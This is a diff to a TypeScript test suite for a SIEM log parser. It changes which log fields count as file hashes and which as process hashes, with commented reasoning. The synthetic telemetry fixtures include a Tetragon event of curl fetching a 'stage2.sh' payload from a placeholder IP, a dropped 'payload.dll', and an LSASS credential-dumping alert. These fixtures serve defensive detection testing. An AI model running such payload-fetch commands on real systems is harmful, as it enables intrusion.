@@ -221,7 +221,51 @@ const read = (line: string) => {
   ok(s.np?.file?.hash?.sha256 === "7f83b1657ff1fc53b92dc18148a1d65dfc2d4b1fa3d677284addd200126d9069",
     `6: a SHA-256 reaches file.hash.sha256, lower-cased (got ${JSON.stringify(s.np?.file?.hash?.sha256)})`);
   ok(s.np?.process?.hash?.sha256 === s.np?.file?.hash?.sha256,
-    `6: …and the process hash too, because the record names a process (got ${JSON.stringify(s.np?.process?.hash?.sha256)})`);
+    `6: …and the process hash too, because this record states what a process RAN — EventID 1 with a CommandLine (got ${JSON.stringify(s.np?.process?.hash?.sha256)})`);
+
+  // ── EXSIEM-106-004 ──────────────────────────────────────────────────────
+  // The process side used to be filled whenever the record happened to NAME a
+  // process anywhere, and "names a process" is not evidence about the HASH. A
+  // generic file-create record names the acting process AND a different file's
+  // hash, so cmd.exe's image was given the dropped DLL's hash — a process that
+  // did not run, in the column every reputation lookup and intel join reads.
+  const SHA_DLL = "a".repeat(63) + "b";
+  const fileCreate = read('<14>Oct 10 04:50:01 WIN-DC01 Microsoft-Windows-Sysmon: EventID=11 Image=C:\\Windows\\System32\\cmd.exe '
+    + 'ProcessId=4242 TargetFilename=C:\\Users\\jdoe\\AppData\\Local\\Temp\\payload.dll '
+    + `Hashes: SHA256=${SHA_DLL} User=CORP\\jdoe`);
+  ok(fileCreate.np?.file?.hash?.sha256 === SHA_DLL,
+    `6/106-004: a FileCreate's hash reaches the FILE column — the created file is what it hashes (got ${JSON.stringify(fileCreate.np?.file?.hash?.sha256)})`);
+  ok(fileCreate.np?.process?.hash?.sha256 === undefined,
+    `6/106-004: …and NOT the process column: the record names cmd.exe and a different file, so the hash is unscoped (got ${JSON.stringify(fileCreate.np?.process?.hash?.sha256)})`);
+  ok(fileCreate.p?.fields?.processName || fileCreate.p?.fields?.process_name,
+    "6/106-004: …and it really does name a process, so the refusal is about the hash's scope and not about the process being absent");
+
+  // A CONTAINER IMAGE DIGEST is spelled `sha256:<hex>` — a value PREFIX, which
+  // the key scan used to read as a key, so every pod/layer/image digest became
+  // both the file hash and (where the record also named a process) the process
+  // hash. In a Tetragon process_exec event that stated /usr/bin/curl has the
+  // hash of the image it ran inside.
+  const DIGEST = "2b7d6430f78dcbbfa4a95f0e1e2d33a7f1e5b8c9a0d1e2f3a4b5c6d7e8f90123";
+  const tetragon = read('{"process_exec":{"process":{"pid":174488,"binary":"/usr/bin/curl","arguments":"http://203.0.113.200:8080/stage2.sh",'
+    + `"pod":{"namespace":"storefront","container":{"name":"payments-api","image":{"id":"sha256:${DIGEST}","name":"registry.acme.com/payments-api:1.4.2"}}}}},`
+    + '"node_name":"gke-acme-prod-default-pool-7cf5b4d9-r4nk","time":"2025-03-11T14:02:13.123456789Z"}');
+  ok(tetragon.np?.process?.hash?.sha256 === undefined,
+    `6/106-004: a container image digest is not the process image's hash (got ${JSON.stringify(tetragon.np?.process?.hash?.sha256)})`);
+  ok(tetragon.np?.file?.hash?.sha256 === undefined,
+    `6/106-004: …and not a file hash either — there is no file in a process_exec event (got ${JSON.stringify(tetragon.np?.file?.hash?.sha256)})`);
+  ok((tetragon.p?.iocs ?? []).some((i: string) => String(i).includes(DIGEST)),
+    `6/106-004: …it is still carried as an indicator, so nothing is lost (iocs ${JSON.stringify(tetragon.p?.iocs)})`);
+
+  // The record's OWN WORDS can scope a hash to the process with no command line
+  // at all: Microsoft Defender's evidence[] entry says `entityType: "Process"`,
+  // and Elastic nests the hash inside the process object. Both are promoted,
+  // and the Defender one carries no harvestable process name — which is why
+  // "the record names a process" was the wrong question in both directions.
+  const evidenceEntity = read('{"AlertId":"da-991","Title":"Suspicious credential dumping via LSASS access","Severity":"High",'
+    + '"DetectionSource":"WindowsDefenderAtp","ComputerDnsName":"WKS-22.acme.local",'
+    + `"Evidence":[{"entityType":"Process","fileName":"procdump64.exe","sha256":"${"ab12cd34ef56".repeat(5) + "ab12"}"}]}`);
+  ok(evidenceEntity.np?.process?.hash?.sha256 !== undefined,
+    `6/106-004: an evidence entry whose entityType is Process scopes its sha256 to that process (got ${JSON.stringify(evidenceEntity.np?.process?.hash?.sha256)})`);
   // A scanner naming a digest and NO process must not claim a process hash:
   // "the hash of this file" and "the hash of the process image" are two claims.
   const scan = read('{"scanner":"trivy","artifact":"acme/api:1.4.2","vulnerability_id":"CVE-2024-21626","severity":"CRITICAL","sha256":"ab12cd34ef56ab12cd34ef56ab12cd34ef56ab12cd34ef56ab12cd34ef56ab12"}');
@@ -252,17 +296,43 @@ const read = (line: string) => {
       }
     }
   }
-  ok((counts["file.sha256"] ?? 0) >= 24, `6: file.hash.sha256 on ${counts["file.sha256"] ?? 0} records (floor 24, was 0)`);
+  // EXSIEM-106-004 moved two of these floors DOWN, which a ratchet normally
+  // forbids — so, precisely, with the records named:
+  //
+  //   file.hash.sha256    24 → 17. The seven removed are every `sha256:<hex>`
+  //     PREFIXED VALUE in the corpus: Tetragon's pod image id, Grype's
+  //     ImageID/layerID/imageID/imageDigest, an admission-controller resource
+  //     digest and Aqua's imagehash. Not one is the event's file; all seven are
+  //     container image or layer digests, and all seven are still carried by
+  //     the IOC sweep (asserted above on the Tetragon record).
+  //   process.hash.sha256  6 → 5. Tetragon and Aqua lose theirs for the same
+  //     reason; coverage_realistic_25 (a Defender evidence entry whose
+  //     entityType is Process) GAINS one it should always have had.
+  //
+  // Four of the six were right before and are right now; the floor is lower
+  // because two were wrong, not because the harvest got weaker.
+  ok((counts["file.sha256"] ?? 0) >= 17, `6: file.hash.sha256 on ${counts["file.sha256"] ?? 0} records (floor 17, was 0)`);
   ok((counts["file.sha1"] ?? 0) >= 4, `6: file.hash.sha1 on ${counts["file.sha1"] ?? 0} records (floor 4, was 0)`);
   ok((counts["file.md5"] ?? 0) >= 5, `6: file.hash.md5 on ${counts["file.md5"] ?? 0} records (floor 5, was 0)`);
-  ok((counts["process.sha256"] ?? 0) >= 6, `6: process.hash.sha256 on ${counts["process.sha256"] ?? 0} records (floor 6, was 0)`);
+  ok((counts["process.sha256"] ?? 0) >= 5, `6: process.hash.sha256 on ${counts["process.sha256"] ?? 0} records (floor 5, was 0)`);
   ok(misshaped === 0, `6: every stored hash is lower-case hex of its algorithm's width (${misshaped} are not)`);
-  // Every record with a process hash names a process. The converse is not
-  // asserted: a record may name a file hash without any process at all.
-  const orphan = records.filter((r) => r.np?.process?.hash?.sha256
-    && !(r.np?.process?.name || r.np?.process?.executable || r.np?.process?.command_line));
-  ok(orphan.length === 0,
-    `6: no process hash without a process (${orphan.map((r) => r.p.parserUsed).join(", ")})`);
+  // EXSIEM-106-004: every record with a process hash scopes that hash to a
+  // process IN ITS OWN WORDS. This used to read "names a process", which is a
+  // fact about the record and not about the hash — it admitted every
+  // file-create/file-delete/image-load record and excluded a Defender evidence
+  // entry that says `entityType: "Process"` outright. Checked against the raw
+  // line, so a parser cannot satisfy it by inventing a process.
+  const scoped = /process[._]hash[._](?:sha256|sha1|md5)|(?:^|[\s\t,{])"?process_?hash"?\s*[=:]|"process(?:_exec)?"\s*:\s*\{[^{}]{0,600}?"hash"\s*:\s*\{|"entityType"\s*:\s*"Process"/i;
+  const execution = /(?:^|[\s\t,{])"?(?:command_?line|cmd_?line|cmdline|cmd|process_?command_?line|arguments|args)"?\s*[=:]/i;
+  const otherFile = /(?:^|[\s\t,{])"?(?:TargetFilename|target_filename|TargetObject|TargetImage|ImageLoaded|target_?path|destination_?path|dest_?path|new_file_path)"?\s*[=:]/i;
+  const unscoped = records.filter((r) => r.np?.process?.hash?.sha256
+    && !(scoped.test(r.line) || (execution.test(r.line) && !otherFile.test(r.line))));
+  ok(unscoped.length === 0,
+    `6: no process hash the record does not scope to a process (${unscoped.map((r) => r.p.parserUsed).join(", ")})`);
+  // And the floor is not met by one parser: a rule that happens to fit a single
+  // vendor is not a rule.
+  const scopers = new Set(records.filter((r) => r.np?.process?.hash?.sha256).map((r) => r.p.parserUsed));
+  ok(scopers.size >= 3, `6: the process-scoped hashes come from ${scopers.size} different parsers [${[...scopers].join(", ")}]`);
 }
 
 // ── 7. A dotted ECS key does not also become a label ──────────────────────
@@ -310,7 +380,9 @@ const read = (line: string) => {
       }
     }
   }
-  ok(checked >= 105, `8: ${checked} stored rule/hash values to trace`);
+  // 105 → 102 with EXSIEM-106-004: three of the values that used to be traced
+  // were container image digests this harvest no longer reads as hashes.
+  ok(checked >= 102, `8: ${checked} stored rule/hash values to trace`);
   ok(untraceable === 0, `8: every one appears in its own record (${untraceable} do not)\n      ${ex.join("\n      ")}`);
 }
 
